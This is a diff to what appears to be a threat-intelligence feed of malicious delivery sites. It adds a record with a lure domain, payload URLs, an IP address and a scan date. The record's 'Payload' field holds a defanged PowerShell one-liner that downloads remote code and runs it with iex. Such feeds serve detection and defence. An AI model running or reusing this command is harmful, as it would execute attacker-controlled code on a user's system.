@@ -1,5 +1,31 @@
 [
   {
+    "UrlDomain": "ironemic.com",
+    "DeliveryUrl": [
+      "ballardinteractive.com"
+    ],
+    "PayloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "IP": [
+      "172.67.208.115"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxoqhk6h17bd0omlmxkdsflx",
+    "ScannedAt": "2026-12-15T13:25:04.530000+00:00"
+  },
+  {
     "UrlDomain": "alwahadomestic.ae",
     "DeliveryUrl": [
       "browser.older-codes.beer"
